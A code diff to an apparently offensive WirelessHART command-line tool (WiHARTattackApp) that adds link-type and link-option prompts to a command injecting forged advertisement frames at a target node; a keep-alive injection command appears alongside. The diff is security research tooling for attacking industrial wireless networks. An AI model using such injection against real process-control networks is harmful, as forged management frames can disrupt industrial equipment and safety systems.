@@ -15,6 +15,7 @@ from prompt_toolkit.completion import WordCompleter
 from prompt_toolkit.formatted_text import ANSI
 
 from whad.cli.app import CommandLineDeviceSink, run_app
+from whad.hub.dot15d4 import LinkOptions, LinkType
 from whad.wihart.connector.sniffer import Sniffer
 from whad.wihart.connector.injector import Injector
 from whad.scapy.layers.wirelesshart import WirelessHart_DataLink_Advertisement
@@ -206,10 +207,37 @@ class WiHARTattackApp(CommandLineDeviceSink):
     def _cmd_adv(self, args):
         dst = int(input("Target node (ID) > "), 0)
         wait = int(input("Wait offset > "), 0)
+        type = None
+        match input("type [BR | JO | NO | DI] >"):
+            case "BR":
+                type = LinkType.BROADCAST
+            case "JO":
+                type = LinkType.JOIN
+            case "NO":
+                type = LinkType.NORMAL
+            case "DI": 
+                type= LinkType.DISCOVERY
+            case _:
+                print("No matching type")
+                return
+
+        options = None
+        match input("options [RC | TR | SH] >"):
+            case "RC":
+                options = LinkOptions.RECEIVE
+            case "TR":
+                options = LinkOptions.TRANSMIT
+            case "SH":
+                options = LinkOptions.SHARED
+            case _ :
+                print("No matching options ")
+                return
+
+
         print("[*] Injecting advertisement...")
         self._inject(self.injector.send_fake_advertisement, dst,
-                     channel_map=1, superframes=[], wait_offset=wait)
-
+                     channel_map=1, superframes=[], wait_offset=wait, link_type=type, link_options=options)
+        
     def _cmd_ka(self, args):
         dst = int(input("Target node (ID) > "), 0)
         print(f"[*] Injecting keep-alive from 0x1 to {dst}...")
